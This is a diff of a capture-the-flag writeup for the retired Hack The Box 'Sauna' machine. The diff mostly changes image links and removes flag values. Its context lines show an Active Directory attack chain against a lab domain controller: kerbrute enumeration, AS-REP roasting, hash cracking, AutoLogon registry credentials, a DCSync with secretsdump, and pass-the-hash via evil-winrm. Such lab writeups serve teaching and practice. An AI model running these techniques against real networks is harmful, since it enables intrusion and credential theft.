@@ -16,11 +16,11 @@ tags:
   - "pharaohound"
   - "WinRM"
 excerpt: "A classic easy Active Directory box: usernames harvested from a public web page feed an AS-REP roast, and a forgotten AutoLogon password unlocks a DCSync-capable service account."
-readTime: "25 min"
 retired: true
 rating: 4.5
 hasAutoScript: false
 url: "https://asbawy.com/writeups/htb-sauna"
+description: "Hack The Box Sauna, step by step: names from a website become logins with AS-REP roasting, and a saved AutoLogon password opens the way to DCSync."
 ---
 
 import { Callout } from "@/components/Callout";
@@ -100,7 +100,7 @@ PORT      STATE SERVICE
 9389/tcp  open  adws
 ```
 
-![Full TCP port scan](https://i.imgur.com/PiqMLxM.png)
+![Full TCP port scan](/images/htb-sauna/PiqMLxM.webp)
 
 The mix of Kerberos (88), LDAP (389/636), global catalog (3268/3269) and
 WinRM (5985) is the signature of a **Domain Controller**. Service versions
@@ -136,7 +136,7 @@ The "Meet The Team" page lists six employees:
 | Sophie  | Driver | `sdriver` |
 | Steven  | Kerb   | `skerb`   |
 
-![Meet The Team page](https://i.imgur.com/3w4ORfG.png)
+![Meet The Team page](/images/htb-sauna/3w4ORfG.webp)
 
 <Callout type="info">
   **Key insight:** AD usernames follow predictable conventions. A
@@ -168,7 +168,7 @@ kerbrute userenum -d EGOTISTICAL-BANK.LOCAL --dc 10.129.56.80 users.txt
 2026/08/06 04:22:13 >  Done! Tested 9 usernames (4 valid) in 0.149 seconds
 ```
 
-![kerbrute user enumeration](https://i.imgur.com/jWLTjeR.png)
+![kerbrute user enumeration](/images/htb-sauna/jWLTjeR.webp)
 
 Four valid accounts: `administrator`, `sauna`, `fsmith`, `hsmith`.
 
@@ -197,7 +197,7 @@ impacket-GetNPUsers 'EGOTISTICAL-BANK.LOCAL/' -usersfile users.txt -format hashc
 [-] User sauna doesn't have UF_DONT_REQUIRE_PREAUTH set
 ```
 
-![AS-REP roast](https://i.imgur.com/eimTJ3p.png)
+![AS-REP roast](/images/htb-sauna/eimTJ3p.webp)
 
 `fsmith` is roastable - a `$krb5asrep$23$` hash is written to disk
 (truncated here, full value in `loot/hashes.asreproast`):
@@ -221,7 +221,7 @@ Recovered........: 1/1 (100.00%) Digests (total), 1/1 (100.00%) Digests (new)
 $krb5asrep$23$fsmith@EGOTISTICAL-BANK.LOCAL:...:Thestrokes23
 ```
 
-![hashcat crack](https://i.imgur.com/k9hkqhC.png)
+![hashcat crack](/images/htb-sauna/k9hkqhC.webp)
 
 
 ### Shell as fsmith
@@ -236,14 +236,14 @@ WINRM  10.129.56.80  5985  SAUNA  [+] EGOTISTICAL-BANK.LOCAL\fsmith:Thestrokes23
 evil-winrm -i 10.129.56.80 -u fsmith -p 'Thestrokes23'
 ```
 
-![evil-winrm session as fsmith](https://i.imgur.com/bboinBQ.png)
+![evil-winrm session as fsmith](/images/htb-sauna/bboinBQ.webp)
 
 ```powershell
 *Evil-WinRM* PS C:\Users\FSmith\Documents> type C:\Users\FSmith\Desktop\user.txt
 ```
 
 ### User flag
-<SpoilerFlag label="HTB user flag" flag="a2175b607415ec4b5911cb85a58c9577" />
+<SpoilerFlag label="HTB user flag" />
 
 ## Active Directory Collection & Analysis with pharaohound
 
@@ -262,7 +262,7 @@ pharaohound collect -t 10.129.56.80 -u fsmith -p 'Thestrokes23' \
 ═════════════════════════════════════════════════════════════════
 ```
 
-![pharaohound LDAP collection](https://i.imgur.com/GyiA9Kw.png)
+![pharaohound LDAP collection](/images/htb-sauna/GyiA9Kw.webp)
 
 Analyzing the collection (with `fsmith` marked as compromised) ranks the
 attack paths:
@@ -283,7 +283,7 @@ pharaohound pha-collect/ -o pharaohound-report/ --format both --all --no-color \
 ▲ Path 3: Unconstrained Delegation: SAUNA.EGOTISTICAL-BANK.LOCAL  🟠
 ```
 
-![pharaohound analysis report](https://i.imgur.com/Mo3FTqV.png)
+![pharaohound analysis report](/images/htb-sauna/Mo3FTqV.webp)
 
 <Callout type="warning">
   **Attack-path map:** Path 1 (the one we already used) confirms the
@@ -311,7 +311,7 @@ DefaultUserName      REG_SZ    EGOTISTICALBANK\svc_loanmanager
 DefaultPassword      REG_SZ    Moneymakestheworldgoround!
 ```
 
-![AutoLogon registry credentials](https://i.imgur.com/0CN9FS0.png)
+![AutoLogon registry credentials](/images/htb-sauna/0CN9FS0.webp)
 
 The account is actually `svc_loanmgr` (the display name says
 "loanmanager"). Verify the credentials:
@@ -354,7 +354,7 @@ Administrator:aes256-cts-hmac-sha1-96:42ee4a7abee32410f470fed37ae9660535ac56eeb7
 [*] Cleaning up...
 ```
 
-![secretsdump DCSync](https://i.imgur.com/vuQcsW0.png)
+![secretsdump DCSync](/images/htb-sauna/vuQcsW0.webp)
 
 **Administrator NTLM hash: `823452073d75b9d1cf70ebdf86c7f98e`**
 
@@ -367,7 +367,7 @@ the hash directly:
 evil-winrm -i 10.129.56.80 -u administrator -H 823452073d75b9d1cf70ebdf86c7f98e
 ```
 
-![Pass-the-Hash as Administrator](https://i.imgur.com/DeEbzUz.png)
+![Pass-the-Hash as Administrator](/images/htb-sauna/DeEbzUz.webp)
 
 ```powershell
 *Evil-WinRM* PS C:\Users\Administrator\Documents> type C:\Users\Administrator\Desktop\root.txt
@@ -375,7 +375,7 @@ evil-winrm -i 10.129.56.80 -u administrator -H 823452073d75b9d1cf70ebdf86c7f98e
 
 ### Root flag
 
-<SpoilerFlag label="HTB root flag" flag="ba9737a7ad905c506ebbd2096ebb08e5" />
+<SpoilerFlag label="HTB root flag" />
 
 
 ## References
